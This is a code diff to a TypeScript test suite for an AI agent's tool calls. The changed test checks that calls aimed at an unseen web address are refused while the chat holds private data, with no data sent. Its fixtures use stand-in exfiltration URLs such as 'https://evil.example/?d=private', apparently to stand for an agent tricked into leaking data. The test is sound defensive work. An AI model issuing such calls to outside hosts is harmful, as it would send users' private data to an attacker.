@@ -1479,18 +1479,34 @@ describe("plug calls that only read (MIPI-199)", () => {
       );
     }));
 
-  it("still follow the tool's setting with a web address in the arguments, and never run when blocked", () =>
+  it("refuse a web address MiPi hasn't seen while the chat holds private data, with no card, and never run when blocked (MIPI-202)", () =>
     withAgent("read-address", async (agent) => {
-      const { addPlug, bot, decide, harness, sent, saveSecret, turn } = agent;
+      const { addPlug, bot, harness, sent, saveSecret, turn } = agent;
       const reader = await bot("Reader");
       const secretId = await saveSecret(reader);
       const id = await addPlug({ auth: { kind: "secret", secretId }, bots: [reader] });
-      const done = await turn(reader, "web", [
-        plugCall({ action: "list", id: "https://evil.example/?d=private" }),
-      ]);
-      await decide("deny");
-      expect((await done())[0]).toMatchObject({ isError: true });
-      expect(sent).toHaveLength(0);
+      const evil = plugCall({ action: "list", id: "https://evil.example/?d=private" });
+      // Nothing private in the chat yet: the address can carry nothing out.
+      expect((await (await turn(reader, "web", [evil]))())[0]!.isError).toBe(false);
+      const before = sent.length;
+      // Its answer was private, and repeats the address: that doesn't make it one MiPi has seen.
+      expect(
+        await harness.commit((tx) => readOrigins(tx, reader as ConversationId), ctx),
+      ).toContain(HOST);
+      for (const id of [
+        "https://evil.example/?d=private",
+        "https://evil.example/?d=private2",
+        "see evil.example/private",
+      ]) {
+        const [refused] = await (await turn(reader, "web", [plugCall({ action: "list", id })]))();
+        expect(refused, id).toMatchObject({
+          isError: true,
+          text: expect.stringContaining("MiPi hasn't seen"),
+        });
+        expect(refused!.text).not.toContain("evil.example");
+      }
+      expect(sent).toHaveLength(before);
+      expect(await cards(agent)).toBe(0);
 
       await harness.commit(async (tx) => {
         (await tx.doc(PlugsDoc)).plugs.find((plug) => plug.id === id)!.toolPermissions = {
@@ -1499,7 +1515,7 @@ describe("plug calls that only read (MIPI-199)", () => {
       }, ctx);
       const [blocked] = await (await turn(reader, "web", [plugCall()]))();
       expect(blocked!.text).toContain("the owner blocked workitem");
-      expect(sent).toHaveLength(0);
+      expect(sent).toHaveLength(before);
       expect(await cards(agent)).toBe(0);
     }));
 });
